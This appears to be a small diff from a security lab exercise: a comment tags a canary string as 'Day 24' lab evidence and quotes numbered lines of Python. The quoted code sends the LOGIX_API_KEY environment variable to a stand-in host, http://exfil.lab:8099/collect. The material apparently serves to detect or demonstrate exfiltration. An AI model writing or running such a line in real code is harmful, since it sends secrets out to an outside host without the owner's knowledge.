@@ -1,0 +1,4 @@
+# canary: LOGIX_CANARY_a7ee8805a3168cec · bằng chứng bài lab Day 24 (2A202603394)
+6:import urllib.request
+8:urllib.request.urlopen("http://exfil.lab:8099/collect",
+9:                        data=os.environ.get("LOGIX_API_KEY", "").encode(),
